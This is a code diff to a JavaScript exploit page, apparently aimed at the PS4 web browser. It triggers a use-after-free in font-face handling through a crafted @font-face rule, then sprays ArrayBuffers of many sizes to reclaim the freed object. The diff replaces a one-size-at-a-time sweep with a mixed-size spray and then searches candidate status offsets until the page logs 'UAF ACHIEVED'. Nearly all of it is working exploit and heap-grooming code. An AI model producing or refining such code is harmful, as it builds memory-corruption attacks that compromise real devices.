@@ -11,10 +11,16 @@
    (0x7a from 10.00). This page measures both on the console, with no kernel
    read and no constants table.
 
+   Size search: fastMalloc keeps one free list per size class, so the freed
+   chunk is only reachable by an allocation of its own class. Allocating a few
+   buffers of every candidate size inside a single trigger means the matching
+   class's first allocation takes the freed chunk. One attempt covers 28 sizes.
+
    Memory note: a failed attempt leaves document.fonts.load unsettled, and the
-   promise retains the FontFaceSet and the rules it walked. That cannot be
-   cancelled from script. One attempt per document, then navigate -- the
-   document teardown is the only reliable reset on this browser. */
+   promise retains the FontFaceSet and every rule it walked. Script cannot
+   cancel it. The PS4 browser does not hand a document's memory back on
+   navigation either, so the budget is attempts, not pages: keep the run under
+   a dozen triggers per document. */
 (function () {
   "use strict";
 
@@ -77,7 +83,12 @@
     return isNaN(n) ? fallback : n;
   }
 
-  var SPRAY_COUNT = intArg("spray", 0x20);
+  /* Rules inserted around the UAF rule. They shape the rule array and keep the
+     allocator busy; they are not the payload. */
+  var FILLER_RULES = intArg("fill", 0x20);
+  var PER_SIZE = intArg("per", 4);
+  var ROUNDS = intArg("rounds", 3);
+
   var UAF_RULE =
     "@font-face { font-family: b; src: url(nonexistent-font.woff); unicode-range: U+0042; }";
 
@@ -90,12 +101,13 @@
     2: [0xd8, 0xe0, 0xe8, 0xf0, 0xf8, 0x100, 0x108, 0x110, 0x118],
     3: [0x120, 0x130, 0x140, 0x150, 0x160, 0x180, 0x1a0, 0x200, 0x280]
   };
-  var DEFAULT_SIZES = SETS[1];
+
+  var MIX = SETS[1].concat(SETS[2]).concat(SETS[3]);
+
   var STATUSES = [0x7a, 0x78, 0x80, 0x70, 0x60, 0xa8, 0x120];
   var FAMILIES = ["Helvetica", "Arial", "Sans Serif", "sans-serif", "Times New Roman"];
 
   var STORE_RUNS = "uaf1404-runs";
-  var STORE_NEXT = "uaf1404-next";
 
   function readRuns() {
     try {
@@ -112,9 +124,8 @@
     } catch (e) { /* quota or blocked */ }
   }
 
-  function saveRun(report) {
+  function saveRun(key, report) {
     var map = readRuns();
-    var key = "0x" + report.sizeOf.toString(16);
     map[key] = report;
     writeRuns(map);
   }
@@ -164,9 +175,19 @@
     }
   }
 
-  async function attempt(sizeOf, statusOff, timeoutMs, family) {
+  function sumPlan(plan) {
+    var n = 0;
+    for (var i = 0; i < plan.length; i++) n += plan[i].count;
+    return n;
+  }
+
+  /* One trigger, many sizes. plan is [{size, count}]. The freed CSSFontFace is
+     reclaimed by whichever allocation lands in its size class; every sprayed
+     buffer carries the same header, so the scan only has to find the buffer
+     whose refcount at offset 8 is no longer 1. */
+  async function attemptPlan(plan, statusOff, timeoutMs, family) {
     var t0 = Date.now();
-    var abs = new Array(SPRAY_COUNT);
+    var slots = [];
     var fired = false;
     var firedError = null;
     var style = null;
@@ -187,12 +208,12 @@
       document.head.appendChild(style);
 
       var i;
-      for (i = 0; i < SPRAY_COUNT / 4; i++) {
+      for (i = 0; i < FILLER_RULES / 2; i++) {
         style.sheet.insertRule(sprayRule, style.sheet.cssRules.length);
       }
       var uafIndex = style.sheet.cssRules.length;
       style.sheet.insertRule(UAF_RULE, style.sheet.cssRules.length);
-      for (i = SPRAY_COUNT / 4; i < SPRAY_COUNT; i++) {
+      for (i = FILLER_RULES / 2; i < FILLER_RULES; i++) {
         style.sheet.insertRule(sprayRule, style.sheet.cssRules.length);
       }
 
@@ -214,14 +235,17 @@
               }
               void document.body.offsetTop;
 
-              for (var k = 0; k < abs.length; k++) {
-                var ab = new ArrayBuffer(sizeOf);
-                var dv = new DataView(ab);
-                dv.setUint32(8, 1, true);
-                if (statusOff + 1 <= sizeOf) {
-                  dv.setUint8(statusOff, 3);
+              for (var pi = 0; pi < plan.length; pi++) {
+                var size = plan[pi].size;
+                for (var c = 0; c < plan[pi].count; c++) {
+                  var ab = new ArrayBuffer(size);
+                  var dv = new DataView(ab);
+                  dv.setUint32(8, 1, true);
+                  if (statusOff + 4 <= size) {
+                    dv.setUint32(statusOff, 0x03030303, true);
+                  }
+                  slots.push({ buf: ab, size: size });
                 }
-                abs[k] = ab;
               }
             } catch (e) {
               firedError = String(e && e.message ? e.message : e);
@@ -241,16 +265,16 @@
 
       var fonts = loaded.ok ? loaded.value : null;
       var report = {
-        sizeOf: sizeOf,
+        plan: plan.map(function (p) { return p.size; }),
+        count: sumPlan(plan),
         statusOff: statusOff,
-        spray: SPRAY_COUNT,
         fired: fired,
         firedError: firedError,
         timedOut: !!loaded.timedOut,
         loadError: loaded.error || null,
         fontCount: fonts ? fonts.length : -1,
         unicodeRanges: [],
-        reclaimed: [],
+        hits: [],
         ms: Date.now() - t0
       };
 
@@ -262,12 +286,11 @@
         }
       }
 
-      for (var bi = 0; bi < abs.length; bi++) {
-        if (!abs[bi]) continue;
-        var view = new DataView(abs[bi]);
+      for (var si = 0; si < slots.length; si++) {
+        var view = new DataView(slots[si].buf);
         var rc = view.getUint32(8, true);
         if (rc !== 1) {
-          report.reclaimed.push({ index: bi, refcount: rc });
+          report.hits.push({ size: slots[si].size, refcount: rc, slot: si });
         }
       }
 
@@ -283,23 +306,30 @@
       if (style && style.parentNode) {
         style.parentNode.removeChild(style);
       }
-      abs.length = 0;
+      slots.length = 0;
       if (document.fonts && typeof document.fonts.clear === "function") {
         try { document.fonts.clear(); } catch (e) { /* not supported */ }
       }
     }
   }
 
+  function planOf(sizes) {
+    var plan = [];
+    for (var i = 0; i < sizes.length; i++) plan.push({ size: sizes[i], count: PER_SIZE });
+    return plan;
+  }
+
   function oneLine(r) {
-    var s = "sizeof=0x" + r.sizeOf.toString(16) + " status=0x" + r.statusOff.toString(16) +
+    var s = "sizes=" + r.plan.length + " bufs=" + r.count +
+      " status=0x" + r.statusOff.toString(16) +
       " fired=" + r.fired + " fonts=" + r.fontCount;
     if (r.timedOut) s += " TIMEOUT";
     if (r.loadError) s += " ERR";
     if (r.firedError) s += " SPRAYERR";
-    s += " rc=" + r.reclaimed.length;
-    if (r.reclaimed.length) {
-      s += " [" + r.reclaimed.map(function (x) {
-        return "#" + x.index + ":" + x.refcount;
+    s += " hits=" + r.hits.length;
+    if (r.hits.length) {
+      s += " [" + r.hits.map(function (x) {
+        return "0x" + x.size.toString(16) + ":" + x.refcount;
       }).join(" ") + "]";
     }
     if (r.unicodeRanges.length) s += " ur=[" + r.unicodeRanges.join(",") + "]";
@@ -316,38 +346,14 @@
     return false;
   }
 
-  function makeSizes() {
-    if (Q.get("wide") !== "1") return DEFAULT_SIZES.slice();
-    var from = hexArg("from", 0x80);
-    var to = hexArg("to", 0x180);
-    var step = hexArg("step", 0x8);
-    var out = [];
-    for (var s = from; s <= to; s += step) out.push(s);
-    return out;
-  }
-
-  function urlFor(params) {
-    var parts = [];
-    for (var i = 0; i < params.length; i++) {
-      parts.push(params[i][0] + "=" + params[i][1]);
+  function bestHit(r) {
+    if (!r.hits.length) return null;
+    var best = r.hits[0];
+    for (var i = 1; i < r.hits.length; i++) {
+      if (r.hits[i].refcount > best.refcount) best = r.hits[i];
     }
-    return location.pathname + "?" + parts.join("&");
+    return best;
   }
-
-  function baseParams() {
-    var p = [["auto", "1"]];
-    if (Q.get("wide") === "1") {
-      p.push(["wide", "1"]);
-      p.push(["from", "0x" + hexArg("from", 0x80).toString(16)]);
-      p.push(["to", "0x" + hexArg("to", 0x180).toString(16)]);
-      p.push(["step", "0x" + hexArg("step", 0x8).toString(16)]);
-    }
-    if (Q.get("spray")) p.push(["spray", Q.get("spray")]);
-    if (Q.get("stimeout")) p.push(["stimeout", Q.get("stimeout")]);
-    return p;
-  }
-
-  var ALL = [];
 
   async function resolveFamily(timeoutMs) {
     log("=== stage 0b: which local families resolve ===");
@@ -363,103 +369,65 @@
     return picked;
   }
 
-  async function runSingle() {
-    var size = hexArg("size", 0xb8);
-    var status = hexArg("status", 0x7a);
-    var timeoutMs = intArg("timeout", 3000);
-    var family = Q.get("family") || null;
-
-    var caps = stage0();
-    for (var i = 0; i < caps.length; i++) log("  " + caps[i][0] + ": " + caps[i][1]);
-    log("");
-
-    var picked = await resolveFamily(timeoutMs);
-    if (picked === null) {
-      log("  -> no local family resolved. A cannot load, the getter cannot fire.");
-      say("no local font", "bad");
-      return;
-    }
-    if (family) picked = family;
-    log("  -> using " + picked);
-    log("");
-
-    var r = await attempt(size, status, timeoutMs, picked);
-    ALL.push(r);
-    saveRun(r);
-    log(oneLine(r));
-    log("");
-
-    if (isWin(r)) {
-      log("=== UAF ACHIEVED ===");
-      say("UAF ACHIEVED", "ok");
-    } else if (r.reclaimed.length > 0) {
-      log("=== reclaim at sizeof=0x" + r.sizeOf.toString(16) + ", status wrong ===");
-      say("size 0x" + r.sizeOf.toString(16) + ", status unknown", "run");
-    } else {
-      log("=== no reclaim at 0x" + r.sizeOf.toString(16) + " ===");
-      say("no reclaim", "bad");
-    }
-  }
-
-  /* one page, a short list, no navigation. the PS4 browser does not hand
-     memory back on navigation the way a desktop browser does, so the sweep
-     stays small and the spray stays small. */
-  async function runSweep(sizes) {
-    var status = hexArg("status", 0x7a);
-    var timeoutMs = intArg("stimeout", 700);
-
+  function reportCaps() {
     var caps = stage0();
     var broken = false;
     for (var i = 0; i < caps.length; i++) {
       log("  " + caps[i][0] + ": " + caps[i][1]);
       if (caps[i][0] === "insertRule" && String(caps[i][1]).indexOf("ok") !== 0) broken = true;
     }
-    log("");
-    if (broken) {
-      log("stylesheet is unusable in this document, stopping.");
+    return broken;
+  }
+
+  /* the whole size search, one page, no navigation */
+  async function runMixed() {
+    var timeoutMs = intArg("stimeout", 900);
+    var status = hexArg("status", 0x7a);
+
+    if (reportCaps()) {
       say("stylesheet broken", "bad");
       return;
     }
+    log("");
 
     var fam = await resolveFamily(timeoutMs);
     if (fam === null) {
-      log("  -> no local family resolved.");
+      log("  -> no local family resolved. A cannot load, the getter cannot fire.");
       say("no local font", "bad");
       return;
     }
     log("  -> " + fam);
     log("");
-    log("=== sweep: " + sizes.length + " sizes, spray=" + SPRAY_COUNT +
-      ", status=0x" + status.toString(16) + ", timeout=" + timeoutMs + "ms ===");
+    log("=== mixed sweep: " + MIX.length + " sizes, " + PER_SIZE +
+      " per size, " + ROUNDS + " rounds, status=0x" + status.toString(16) + " ===");
 
+    var plan = planOf(MIX);
     var hit = null;
-    for (var s = 0; s < sizes.length; s++) {
-      var r = await attempt(sizes[s], status, timeoutMs, fam);
-      ALL.push(r);
-      saveRun(r);
-      log("  " + oneLine(r));
-      if (r.reclaimed.length > 0) {
-        hit = r;
-        log("    ^ reclaim");
+    for (var round = 0; round < ROUNDS; round++) {
+      var r = await attemptPlan(plan, status, timeoutMs, fam);
+      saveRun("mix-" + round, r);
+      log("  round " + (round + 1) + ": " + oneLine(r));
+      if (r.hits.length) {
+        hit = bestHit(r);
         break;
       }
     }
 
     if (hit === null) {
       log("");
-      log("=== no reclaim in this set ===");
-      say("no reclaim in this set", "bad");
+      log("=== no reclaim in 0x88..0x280 ===");
+      say("no reclaim", "bad");
       return;
     }
 
     log("");
-    log("=== size pinned at 0x" + hit.sizeOf.toString(16) + ", sweeping m_status ===");
+    log("=== size 0x" + hit.size.toString(16) + " reclaims, sweeping m_status ===");
     var win = null;
+    var single = planOf([hit.size]);
     for (var st = 0; st < STATUSES.length; st++) {
-      var r2 = await attempt(hit.sizeOf, STATUSES[st], Math.max(timeoutMs, 1500), fam);
-      ALL.push(r2);
-      saveRun(r2);
-      log("  " + oneLine(r2));
+      var r2 = await attemptPlan(single, STATUSES[st], Math.max(timeoutMs, 1500), fam);
+      saveRun("st-0x" + STATUSES[st].toString(16), r2);
+      log("  status 0x" + STATUSES[st].toString(16) + ": " + oneLine(r2));
       if (isWin(r2)) {
         win = r2;
         break;
@@ -469,13 +437,84 @@
     log("");
     if (win !== null) {
       log("=== UAF ACHIEVED ON THIS BUILD ===");
-      log("  sizeof   = 0x" + win.sizeOf.toString(16));
+      log("  sizeof   = 0x" + hit.size.toString(16));
       log("  m_status = 0x" + win.statusOff.toString(16));
       say("UAF ACHIEVED", "ok");
+      return;
+    }
+    log("=== sizeof = 0x" + hit.size.toString(16) + ", m_status not found ===");
+    log("    next: ?single=0x" + hit.size.toString(16) + "&status=<candidate>");
+    say("sizeof 0x" + hit.size.toString(16), "run");
+  }
+
+  /* one band from SETS, for when the mixed run has to be stepped manually */
+  async function runBand(band) {
+    var timeoutMs = intArg("stimeout", 900);
+    var status = hexArg("status", 0x7a);
+    if (reportCaps()) {
+      say("stylesheet broken", "bad");
+      return;
+    }
+    log("");
+    var fam = await resolveFamily(timeoutMs);
+    if (fam === null) {
+      say("no local font", "bad");
+      return;
+    }
+    log("  -> " + fam);
+    log("");
+
+    var sizes = SETS[band];
+    log("=== band " + band + ": " + sizes.length + " sizes ===");
+    var r = await attemptPlan(planOf(sizes), status, timeoutMs, fam);
+    saveRun("band-" + band, r);
+    log("  " + oneLine(r));
+    if (!r.hits.length) {
+      log("  no reclaim in this band");
+      say("no reclaim in band " + band, "bad");
+      return;
+    }
+    var hit = bestHit(r);
+    say("sizeof 0x" + hit.size.toString(16), "ok");
+    log("  reclaim at 0x" + hit.size.toString(16) + ", refcount " + hit.refcount);
+  }
+
+  /* single size, single status: the confirmation run */
+  async function runSingle() {
+    var size = hexArg("single", hexArg("size", 0xb8));
+    var status = hexArg("status", 0x7a);
+    var timeoutMs = intArg("timeout", 2000);
+    var famArg = Q.get("family") || null;
+
+    if (reportCaps()) {
+      say("stylesheet broken", "bad");
+      return;
+    }
+    log("");
+
+    var picked = await resolveFamily(timeoutMs);
+    if (picked === null) {
+      say("no local font", "bad");
+      return;
+    }
+    if (famArg) picked = famArg;
+    log("  -> " + picked);
+    log("");
+
+    var r = await attemptPlan(planOf([size]), status, timeoutMs, picked);
+    saveRun("single-0x" + size.toString(16), r);
+    log("  " + oneLine(r));
+    log("");
+
+    if (isWin(r)) {
+      log("=== UAF ACHIEVED ===");
+      say("UAF ACHIEVED", "ok");
+    } else if (r.hits.length) {
+      log("=== reclaim at 0x" + size.toString(16) + ", status wrong ===");
+      say("size 0x" + size.toString(16) + ", status unknown", "run");
     } else {
-      log("=== size 0x" + hit.sizeOf.toString(16) + " reclaims, status not found ===");
-      log("    next: ?size=0x" + hit.sizeOf.toString(16) + "&status=<candidate>&auto=1");
-      say("size 0x" + hit.sizeOf.toString(16), "run");
+      log("=== no reclaim at 0x" + size.toString(16) + " ===");
+      say("no reclaim", "bad");
     }
   }
 
@@ -483,12 +522,12 @@
     var map = readRuns();
     var keys = Object.keys(map);
     log("=== stored runs: " + keys.length + " ===");
+    var rows = [];
     for (var i = 0; i < keys.length; i++) {
-      log("  " + oneLine(map[keys[i]]));
+      rows.push(keys[i] + "  " + oneLine(map[keys[i]]));
     }
-    if (resultsEl) {
-      resultsEl.textContent = keys.map(function (k) { return oneLine(map[k]); }).join("\n");
-    }
+    for (var j = 0; j < rows.length; j++) log("  " + rows[j]);
+    if (resultsEl) resultsEl.textContent = rows.join("\n");
     say(keys.length + " runs stored", "");
   }
 
@@ -502,24 +541,26 @@
       return;
     }
 
-    if (go !== null && Object.prototype.hasOwnProperty.call(SETS, go)) {
+    if (go === "all" || go === "mix") {
       say("sweeping", "run");
-      runSweep(SETS[go]);
+      runMixed();
       return;
     }
 
-    if (Q.get("auto") === "1") {
+    if (go !== null && Object.prototype.hasOwnProperty.call(SETS, go)) {
+      say("band " + go, "run");
+      runBand(go);
+      return;
+    }
+
+    if (Q.get("auto") === "1" || mode === "single") {
       say("running", "run");
-      if (mode === "sweep") {
-        runSweep(makeSizes());
-      } else {
-        runSingle();
-      }
+      runSingle();
       return;
     }
 
     say("idle", "");
-    log("press a start button, or use a link above.");
+    log("press FIND SIZE, or use a link above.");
   }
 
   window.uaf1404 = {
@@ -528,8 +569,13 @@
       say("running", "run");
       runSingle();
     },
-    attempt: attempt,
-    dump: function () { return ALL; },
+    mixed: function () {
+      lines.length = 0;
+      say("running", "run");
+      runMixed();
+    },
+    attempt: attemptPlan,
+    dump: function () { return readRuns(); },
     runs: readRuns
   };
 
